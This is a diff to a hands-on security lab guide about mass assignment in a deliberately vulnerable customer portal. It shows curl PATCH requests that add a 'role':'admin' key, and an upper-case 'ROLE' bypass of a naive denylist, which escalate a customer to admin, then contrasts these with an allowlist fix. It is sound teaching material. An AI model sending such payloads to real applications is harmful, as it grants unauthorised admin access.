@@ -13,6 +13,32 @@ severity_reason: A customer makes themselves an admin of the portal
 guide-1-field: customer
 guide-2-field: secret
 guide-2-submit: default
+guide-6-field: customer
+guide-7-field: secret
+guide-7-submit: default
+guide-11-field: customer
+guide-12-field: secret
+guide-12-submit: default
+guide-16-field: customer
+guide-17-field: secret
+guide-17-submit: default
+guide-1-why: Anna is an ordinary customer. She signs in with her own account.
+guide-2-why: She lands on My invoices: a customer. Account would save her name, email and city.
+guide-3-why: The attacker box signs in as Anna too and keeps her session cookie in `~/vulnerable.jar`, so curl can call the profile API as her.
+guide-4-why: The update the Save button sends, with one more key. The helper writes every key to the column of that name: `role` is a column of `customers`, so Anna's row now says `admin`.
+guide-5-why: The portal reads the role when someone signs in, so Anna signs in again in the Victim pane to pick it up.
+guide-6-why: Anna's own username, as before.
+guide-7-why: Her own password. The sign-in reads `admin` from her row and sends her to the back office, with every customer's email and the admin badge on her own name.
+guide-8-why: Naive's sessions are their own: the attacker box signs in as Anna again, with the naive part's jar.
+guide-9-why: The naive fix refuses a body with a `role` key: "You can't change your role."
+guide-10-why: The same key in upper case. The check compares strings exactly and lets `ROLE` by; Postgres folds unquoted names to lower case, so `ROLE` is the column `role`.
+guide-11-why: The Victim pane is on Naive's sign-in page. Anna signs in to pick up the role.
+guide-12-why: The back office again: the denylist missed a spelling.
+guide-13-why: Fixed's own sign-in for the attacker box, as Anna.
+guide-14-why: Fixed copies only `full_name`, `email` and `city` and refuses any other key: "Unexpected field: role."
+guide-15-why: The upper-case spelling is just another unexpected field: "Unexpected field: ROLE."
+guide-16-why: Anna signs in on Fixed to check her role.
+guide-17-why: My invoices: she is still a customer. Neither update reached the database.
 cheatsheet: https://cheatsheetseries.owasp.org/cheatsheets/Mass_Assignment_Cheat_Sheet.html
 source: portal/src/variants/mass-assignment
 ---
@@ -45,45 +71,33 @@ midsommar-pole-7
 ```
 
 She lands on **My invoices**: she is a customer. **Account** shows her profile; she can change her city
-and press **Save** like any customer would. From the attacker box, sign in as Anna and keep the session
-cookie,
+and press **Save** like any customer would. From the attacker box, sign in as Anna and keep her
+session cookie,
 
 ```attacker-terminal
-curl -s -c ~/portal.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://portal:3000/v/mass-assignment/vulnerable/login -d customer=anna.berg -d secret=midsommar-pole-7
+/opt/tools/portal-login.py mass-assignment/vulnerable anna.berg midsommar-pole-7
 ```
 
 then send the profile update the Save button sends, with one more key:
 
 ```attacker-terminal
-curl -s -b ~/portal.jar -w '\n' -X PATCH http://portal:3000/v/mass-assignment/vulnerable/api/profile -H 'content-type: application/json' -d '{"city":"Lund","role":"admin"}'
+curl -s -b ~/vulnerable.jar -w '\n' -X PATCH http://portal:3000/v/mass-assignment/vulnerable/api/profile -H 'content-type: application/json' -d '{"city":"Lund","role":"admin"}'
 ```
 
 `{"ok":true}`. The trace strip shows the statement the helper built,
-`UPDATE customers SET city = $1, role = $2 WHERE id = $3`: Anna's row now says `admin`. Her session
-doesn't know yet. The portal copies the role into the session when she signs in and doesn't read it
-again, so the back office still sends this session to her invoices:
-
-```attacker-terminal
-curl -s -b ~/portal.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' http://portal:3000/v/mass-assignment/vulnerable/admin
-```
-
-`303 -> …/invoices`. The new role takes effect at the next sign-in, which reads it from the database.
-Sign in again with the same jar:
-
-```attacker-terminal
-curl -s -c ~/portal.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://portal:3000/v/mass-assignment/vulnerable/login -d customer=anna.berg -d secret=midsommar-pole-7
-```
-
-`303 -> …/admin`: the portal sends admins to the back office. Look at it:
-
-```attacker-terminal
-curl -s -b ~/portal.jar http://portal:3000/v/mass-assignment/vulnerable/admin | grep -o 'Welcome back, [^<]*'
-```
-
-`Welcome back, anna.berg`. In the Victim pane, sign in again as Anna, with the same name and password:
+`UPDATE customers SET city = $1, role = $2 WHERE id = $3`: Anna's row now says `admin`. The portal
+reads the role when someone signs in, so sign in again as Anna in the Victim pane:
 
 ```victim-link
 login
+```
+
+```victim
+anna.berg
+```
+
+```victim
+midsommar-pole-7
 ```
 
 She lands in the **back office**, with every customer's email, and her own name in the list carries
@@ -91,63 +105,63 @@ the `admin` badge.
 
 **2. Naive fix.** Reset the customer portal first: Anna is an admin now, and all three modes share
 one database. Then switch to *Naive fix* (press `2`). Someone has added a check before the helper: a
-body with a `role` key is refused. Sign in as Anna again,
+body with a `role` key is refused. Sign in as Anna from the attacker box and send the same update:
 
 ```attacker-terminal
-curl -s -c ~/portal-naive.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://portal:3000/v/mass-assignment/naive/login -d customer=anna.berg -d secret=midsommar-pole-7
+/opt/tools/portal-login.py mass-assignment/naive anna.berg midsommar-pole-7
 ```
 
-and send the same update:
-
 ```attacker-terminal
-curl -s -b ~/portal-naive.jar -w '\n' -X PATCH http://portal:3000/v/mass-assignment/naive/api/profile -H 'content-type: application/json' -d '{"city":"Lund","role":"admin"}'
+curl -s -b ~/naive.jar -w '\n' -X PATCH http://portal:3000/v/mass-assignment/naive/api/profile -H 'content-type: application/json' -d '{"city":"Lund","role":"admin"}'
 ```
 
 `{"error":"You can't change your role."}`. Now spell the key in upper case:
 
 ```attacker-terminal
-curl -s -b ~/portal-naive.jar -w '\n' -X PATCH http://portal:3000/v/mass-assignment/naive/api/profile -H 'content-type: application/json' -d '{"city":"Lund","ROLE":"admin"}'
+curl -s -b ~/naive.jar -w '\n' -X PATCH http://portal:3000/v/mass-assignment/naive/api/profile -H 'content-type: application/json' -d '{"city":"Lund","ROLE":"admin"}'
 ```
 
 `{"ok":true}`. `ROLE` is not `role`, so the check lets it through, and the helper builds
 `UPDATE customers SET city = $1, ROLE = $2 WHERE id = $3`. Postgres folds an unquoted identifier to
-lower case, so `ROLE` is the column `role`. Sign in again, and the portal sends her to the back
-office:
+lower case, so `ROLE` is the column `role`. Sign in as Anna in the Victim pane:
 
-```attacker-terminal
-curl -s -c ~/portal-naive.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://portal:3000/v/mass-assignment/naive/login -d customer=anna.berg -d secret=midsommar-pole-7
+```victim
+anna.berg
 ```
 
-```attacker-terminal
-curl -s -b ~/portal-naive.jar http://portal:3000/v/mass-assignment/naive/admin | grep -o 'Welcome back, [^<]*'
+```victim
+midsommar-pole-7
 ```
 
-`Welcome back, anna.berg`. Sign in as Anna in the Victim pane and she is in the back office again.
+The back office again.
 
 **3. Fixed.** Reset the customer portal first (the bypass made Anna an admin), then switch to *Fixed*
-(press `3`). Sign in as Anna with a fresh jar,
+(press `3`). Sign in as Anna from the attacker box and send both updates:
 
 ```attacker-terminal
-curl -s -c ~/portal-fixed.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://portal:3000/v/mass-assignment/fixed/login -d customer=anna.berg -d secret=midsommar-pole-7
-```
-
-and send both updates:
-
-```attacker-terminal
-curl -s -b ~/portal-fixed.jar -w '\n' -X PATCH http://portal:3000/v/mass-assignment/fixed/api/profile -H 'content-type: application/json' -d '{"city":"Lund","role":"admin"}'
+/opt/tools/portal-login.py mass-assignment/fixed anna.berg midsommar-pole-7
 ```
 
 ```attacker-terminal
-curl -s -b ~/portal-fixed.jar -w '\n' -X PATCH http://portal:3000/v/mass-assignment/fixed/api/profile -H 'content-type: application/json' -d '{"city":"Lund","ROLE":"admin"}'
+curl -s -b ~/fixed.jar -w '\n' -X PATCH http://portal:3000/v/mass-assignment/fixed/api/profile -H 'content-type: application/json' -d '{"city":"Lund","role":"admin"}'
 ```
-
-`{"error":"Unexpected field: role."}` and `{"error":"Unexpected field: ROLE."}`. Sign in again:
 
 ```attacker-terminal
-curl -s -c ~/portal-fixed.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://portal:3000/v/mass-assignment/fixed/login -d customer=anna.berg -d secret=midsommar-pole-7
+curl -s -b ~/fixed.jar -w '\n' -X PATCH http://portal:3000/v/mass-assignment/fixed/api/profile -H 'content-type: application/json' -d '{"city":"Lund","ROLE":"admin"}'
 ```
 
-`303 -> …/invoices`: she is still a customer. The **Account** page still saves her name, email and city
+`{"error":"Unexpected field: role."}` and `{"error":"Unexpected field: ROLE."}`. Sign in as Anna in
+the Victim pane:
+
+```victim
+anna.berg
+```
+
+```victim
+midsommar-pole-7
+```
+
+**My invoices**: she is still a customer. The **Account** page still saves her name, email and city
 in every mode.
 
 Reset the customer portal to put the data back.
@@ -187,8 +201,8 @@ name the column `role`. A denylist has to know every spelling of every dangerous
 column someone adds next year (`is_staff`, `credit_limit`) is writable until someone remembers to
 add it.
 
-A session that caches the role, as this portal's does, doesn't make the attack safer: it only
-delays it until the next sign-in.
+The portal reads the role at sign-in and keeps it in the session, so the new role counts from the
+next sign-in: that delays the attack, it doesn't stop it.
 
 ## Fix
 
